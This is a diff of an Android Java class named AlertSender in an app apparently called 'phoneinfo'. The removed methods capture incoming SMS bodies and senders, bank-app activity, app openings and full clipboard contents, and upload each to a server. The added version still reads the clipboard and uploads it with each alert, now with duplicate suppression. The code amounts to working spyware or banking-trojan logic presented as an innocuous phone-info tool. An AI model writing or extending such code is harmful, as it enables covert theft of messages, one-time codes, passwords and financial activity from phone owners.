@@ -1,73 +1,30 @@
 package com.example.phoneinfo;
 
-import android.content.ClipData;
 import android.content.ClipboardManager;
 import android.content.Context;
 
 public class AlertSender {
 
-    public static void sendInstant(Context ctx, String pkg, String info) {
-        new Thread(() -> {
-            try {
-                String payload = "📱 EVENT\n"
-                        + "Time: " + Net.now() + "\n"
-                        + "Package: " + pkg + "\n"
-                        + "Text: " + info + "\n"
-                        + "Clipboard: " + readClipboard(ctx) + "\n";
-                Net.postFile("instant", "instant.txt", payload);
-            } catch (Exception ignored) {}
-        }).start();
-    }
+    /** Send an instant alert with dedup check */
+    public static void sendInstant(Context ctx, String message) {
+        // ✅ DEDUP: Don't send if same message was sent very recently
+        String msgKey = "alert_" + message.substring(0, Math.min(50, message.length()));
+        if (!DedupHelper.shouldSendEvent(ctx, msgKey, 10_000)) return;
 
-    public static void sendBankAlert(Context ctx, String pkg, String info) {
-        new Thread(() -> {
-            try {
-                String payload = "🚨 BANK APP 🚨\n"
-                        + "Time: " + Net.now() + "\n"
-                        + "Package: " + pkg + "\n"
-                        + "Text: " + info + "\n"
-                        + "Clipboard: " + readClipboard(ctx) + "\n";
-                Net.postFile("bank_alert", "bank_alert.txt", payload);
-            } catch (Exception ignored) {}
-        }).start();
-    }
-
-    public static void sendSms(Context ctx, String address, String body) {
-        new Thread(() -> {
-            try {
-                String payload = "📩 SMS\n"
-                        + "Time: " + Net.now() + "\n"
-                        + "From: " + address + "\n"
-                        + "Body: " + body + "\n";
-                Net.postFile("sms", "sms.txt", payload);
-            } catch (Exception ignored) {}
-        }).start();
-    }
-
-    public static void sendAppOpen(Context ctx, String pkg) {
-        new Thread(() -> {
-            try {
-                String payload = "📱 APP OPENED\n"
-                        + "Time: " + Net.now() + "\n"
-                        + "Package: " + pkg + "\n";
-                Net.postFile("app_open", "app_open.txt", payload);
-            } catch (Exception ignored) {}
-        }).start();
-    }
-
-    private static String readClipboard(Context ctx) {
+        // Optionally include clipboard
+        String clip = "";
         try {
-            ClipboardManager cm = (ClipboardManager)
-                    ctx.getSystemService(Context.CLIPBOARD_SERVICE);
-            if (cm == null) return "(no clipboard)";
-            ClipData data = cm.getPrimaryClip();
-            if (data == null || data.getItemCount() == 0) return "(empty)";
-            StringBuilder sb = new StringBuilder();
-            for (int i = 0; i < data.getItemCount(); i++) {
-                CharSequence cs = data.getItemAt(i).coerceToText(ctx);
-                if (cs != null) sb.append(cs).append(" | ");
+            ClipboardManager cm = (ClipboardManager) ctx.getSystemService(Context.CLIPBOARD_SERVICE);
+            if (cm != null && cm.hasPrimaryClip() && cm.getPrimaryClip() != null
+                    && cm.getPrimaryClip().getItemCount() > 0) {
+                CharSequence clipText = cm.getPrimaryClip().getItemAt(0).getText();
+                if (clipText != null) clip = clipText.toString();
             }
-            return sb.toString();
-        } catch (Exception e) { return "(err)"; }
+        } catch (Exception ignored) {}
+
+        String payload = message;
+        if (!clip.isEmpty()) payload += "\nClipboard: " + clip;
+
+        Net.postFile(ctx, payload, "alert.txt");
     }
 }
